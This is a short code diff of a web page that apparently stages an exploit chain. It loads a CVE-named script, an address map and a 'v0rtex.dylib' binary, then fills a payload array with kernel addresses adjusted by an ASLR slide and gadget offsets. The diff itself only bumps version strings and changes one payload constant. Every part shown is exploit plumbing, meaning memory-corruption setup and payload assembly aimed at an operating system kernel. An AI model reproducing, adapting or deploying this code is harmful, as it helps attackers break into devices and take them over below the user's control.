@@ -12,7 +12,7 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
 </script>
 <script>var CVE7117_NOAUTO=1;</script>
 <script src="cve7117.js?v=9"></script>
-<script src="v0map.js?v=1795837204"></script>
+<script src="v0map.js?v=1795840760"></script>
 <script>
 (function(){
   function fn(addr,go){ var x=addr; if(go) new x(x=function(){}); }
@@ -21,7 +21,7 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     // --- async fetch with a repaint between stages, so the status line
     //     always shows the last thing that happened ---
     var names=['pad.bin'];
-    var dylibName='v0rtex.dylib?v=1795837204';
+    var dylibName='v0rtex.dylib?v=1795840760';
     function getBin(url, cb, eb){
       var x=new XMLHttpRequest(); x.open('GET',url,true); x.responseType='arraybuffer';
       x.onload=function(){ if(x.status!==200){ eb('st '+x.status); return; } cb(new Uint8Array(x.response)); };
@@ -145,7 +145,7 @@ window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
     scw[224]=(V0MAP.extra.malloc+slide)>>>0;
     scw[225]=V0MAP.textend;
     scw[226]=V0MAP.datasize;
-    scw[227]=0x1802;
+    scw[227]=0x1002;
     scw[228]=(poolStart>>>0);
     for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];
     var G1=((0x1a0e003e+slide)|1)>>>0;
